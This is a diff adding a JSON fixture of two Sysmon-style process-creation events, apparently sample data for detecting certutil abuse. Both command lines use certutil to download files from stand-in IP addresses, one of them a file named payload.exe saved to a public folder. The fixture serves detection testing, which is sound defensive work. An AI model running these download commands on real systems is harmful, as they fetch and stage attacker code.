@@ -1,0 +1,20 @@
+[
+  {
+    "timestamp": "2026-12-22T09:00:00Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil.exe -urlcache -split -f http://198.51.100.10/payload.exe C:\\Users\\Public\\p.exe",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "CertUtil.exe"
+  },
+  {
+    "timestamp": "2026-12-22T09:00:12Z",
+    "EventID": 1,
+    "Image": "C:\\Windows\\System32\\certutil.exe",
+    "CommandLine": "certutil -verifyctl -f -split https://203.0.113.5/a.txt",
+    "ParentImage": "C:\\Windows\\explorer.exe",
+    "User": "CORP\\ayse.yilmaz",
+    "OriginalFileName": "CertUtil.exe"
+  }
+]
